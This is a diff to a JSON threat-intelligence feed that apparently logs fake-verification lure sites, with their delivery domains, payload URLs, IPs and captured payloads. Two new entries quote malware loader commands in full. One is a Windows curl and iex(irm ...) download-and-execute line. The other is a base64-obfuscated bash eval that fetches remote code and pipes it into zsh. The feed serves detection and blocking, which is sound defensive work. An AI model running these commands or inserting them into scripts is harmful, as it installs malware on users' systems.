@@ -1356,5 +1356,46 @@
     ],
     "ReportId": "cmxeeuzdk05aq0omlki2ld2vm",
     "ScannedAt": "2026-12-08T08:01:53.627000+00:00"
+  },
+  {
+    "UrlDomain": "applelegal.co",
+    "DeliveryUrl": [
+      "worktogetherr.com"
+    ],
+    "PayloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "IP": [
+      "91.108.98.244"
+    ],
+    "Related": [
+      {
+        "Value": "ocaoaooaevcian.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "ReportId": "cmxegplz005im0oml37l3lxco",
+    "ScannedAt": "2026-12-08T08:53:42.210000+00:00"
+  },
+  {
+    "UrlDomain": "rosaviva.org",
+    "DeliveryUrl": [
+      "cloflare-codes.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "79.142.64.233"
+    ],
+    "Related": [],
+    "Payload": "_c84f=3fea6ded679e;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC8zYTRiMTlmMGI1NDIzZjQ5NGMxMDc5MTUyOGVlNDIyOTBjODE1MDhkZGM2MDg1NzY0MGQyNGI5NjJhZjFiZTMzJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxegmop305i30oml7lhx21cy",
+    "ScannedAt": "2026-12-08T08:51:25.786000+00:00"
   }
 ]
